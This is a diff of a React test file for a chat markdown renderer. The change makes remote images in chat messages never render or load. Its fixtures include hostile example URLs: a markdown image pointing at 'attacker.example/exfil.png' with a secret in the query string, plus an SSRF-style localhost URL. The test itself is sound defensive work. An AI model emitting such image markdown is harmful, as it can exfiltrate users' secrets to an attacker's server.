@@ -1,13 +1,11 @@
 // @vitest-environment happy-dom
-import { cleanup, fireEvent, render, screen } from '@testing-library/react'
+import { cleanup, render, screen } from '@testing-library/react'
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest'
 import {
   classifyRemoteChatImageUrl,
-  classifyRemoteImageRefBlock,
-  clearApprovedRemoteChatImageUrlsForTest
+  classifyRemoteImageRefBlock
 } from '../../../../../../shared/native-chat/media/remote-chat-image-url'
 import { NativeChatMarkdown } from '../../markdown/NativeChatMarkdown'
-import { NativeChatLinkClickContext } from '../../links/actions/native-chat-link-click-context'
 import { NativeChatMarkdownImageOwnerContext } from './native-chat-markdown-image-owner'
 import { NativeChatImageAttachments } from './NativeChatImageAttachments'
 import { resetLocalImageCacheState } from '@/components/editor/document-images/local-image-src-cache'
@@ -37,7 +35,6 @@ beforeEach(() => {
 afterEach(() => {
   cleanup()
   resetLocalImageCacheState()
-  clearApprovedRemoteChatImageUrlsForTest()
   vi.unstubAllGlobals()
   vi.restoreAllMocks()
 })
@@ -86,7 +83,7 @@ describe('classifyRemoteChatImageUrl', () => {
 
 describe('NativeChatMarkdown remote image gate', () => {
   it.each(['document', undefined] as const)(
-    'does not auto-fetch remote https or http images in %s variant until user action',
+    'never renders or offers to load a remote https or http image in %s variant',
     (variant) => {
       const content = [
         '![Status badge](https://attacker.example/exfil.png?secret=TOP_SECRET_VALUE)',
@@ -104,19 +101,8 @@ describe('NativeChatMarkdown remote image gate', () => {
       expect(container.textContent).toContain('attacker.example')
       expect(container.textContent).toContain('raw-html.example')
       expect(container.textContent).toContain('127.0.0.1:9999')
-
-      // Plain HTTP exposes only Open in browser (never Load image).
-      expect(screen.getAllByRole('button', { name: 'Load image' })).toHaveLength(2)
-      const openInBrowser = screen.getByRole('link', { name: 'Open in browser' })
-      expect(openInBrowser.getAttribute('href')).toBe('http://127.0.0.1:9999/ssrf.png?k=secret')
-
-      // Clicking Load image loads that specific https image in-place.
-      fireEvent.click(screen.getAllByRole('button', { name: 'Load image' })[0])
-      const imgs = container.querySelectorAll('img')
-      expect(imgs).toHaveLength(1)
-      expect(imgs[0]?.getAttribute('src')).toBe(
-        'https://attacker.example/exfil.png?secret=TOP_SECRET_VALUE'
-      )
+      expect(screen.queryByRole('button', { name: 'Load image' })).toBeNull()
+      expect(screen.getAllByRole('link', { name: 'Open in browser' })).toHaveLength(3)
     }
   )
 
@@ -130,12 +116,12 @@ describe('NativeChatMarkdown remote image gate', () => {
         />
       </NativeChatMarkdownImageOwnerContext>
     )
-    expect(screen.queryByRole('button', { name: 'Load image' })).toBeNull()
+    expect(screen.queryByRole('link', { name: 'Open in browser' })).toBeNull()
     expect(container.querySelectorAll('img')).toHaveLength(2)
   })
 
-  it('gates remote image-ref blocks in both url and path, normalizes protocol-relative loads, and remembers session approval', () => {
-    const { container, unmount } = render(
+  it('keeps remote image-ref blocks in both url and path out of the page', () => {
+    const { container } = render(
       <NativeChatImageAttachments
         blocks={[
           { type: 'image-ref', url: DATA_GIF, alt: 'inline.gif' },
@@ -156,50 +142,9 @@ describe('NativeChatMarkdown remote image gate', () => {
     )
     expect(container.querySelectorAll('img')).toHaveLength(1)
     expect(container.querySelector('img')?.getAttribute('src')).toBe(DATA_GIF)
-    expect(screen.getAllByRole('button', { name: 'Load image' })).toHaveLength(2)
+    expect(screen.queryByRole('button', { name: 'Load image' })).toBeNull()
+    expect(screen.queryByRole('button', { name: 'View image: proto-rel.png' })).toBeNull()
     expect(container.textContent).not.toContain('d=secret')
-
-    // Approve both gated remote image-ref blocks and verify normalized URLs render.
-    for (const button of screen.getAllByRole('button', { name: 'Load image' })) {
-      fireEvent.click(button)
-    }
-    const srcs = [...container.querySelectorAll('img')].map((img) => img.getAttribute('src'))
-    expect(srcs).toEqual([
-      DATA_GIF,
-      'https://attacker.example/from-path.png?d=secret',
-      'https://cdn.example/proto-rel.png'
-    ])
-
-    // Opening the per-message viewer on a loaded remote image-ref must keep stable block identity without looping.
-    fireEvent.click(screen.getByRole('button', { name: 'View image: proto-rel.png' }))
-    expect(screen.getByRole('dialog').querySelector('img')?.getAttribute('src')).toBe(
-      'https://cdn.example/proto-rel.png'
-    )
-
-    // Virtualized row unmount + remount preserves session approval without re-prompting.
-    unmount()
-    const remounted = render(
-      <NativeChatImageAttachments
-        blocks={[{ type: 'image-ref', url: '//cdn.example/proto-rel.png', alt: 'proto-rel.png' }]}
-        runtimeContext={null}
-        enablePreview
-      />
-    )
-    expect(remounted.container.querySelector('img')?.getAttribute('src')).toBe(
-      'https://cdn.example/proto-rel.png'
-    )
-  })
-
-  it('prevents compact wrapped-link click-through when loading a gated remote image', () => {
-    const onLinkClick = vi.fn()
-    render(
-      <NativeChatLinkClickContext.Provider value={onLinkClick}>
-        <NativeChatMarkdownImageOwnerContext value={OWNER}>
-          <NativeChatMarkdown content="[![Badge](https://attacker.example/b.png)](https://dest.example)" />
-        </NativeChatMarkdownImageOwnerContext>
-      </NativeChatLinkClickContext.Provider>
-    )
-    fireEvent.click(screen.getByRole('button', { name: 'Load image' }))
-    expect(onLinkClick).not.toHaveBeenCalled()
+    expect(container.textContent).toContain('cdn.example')
   })
 })
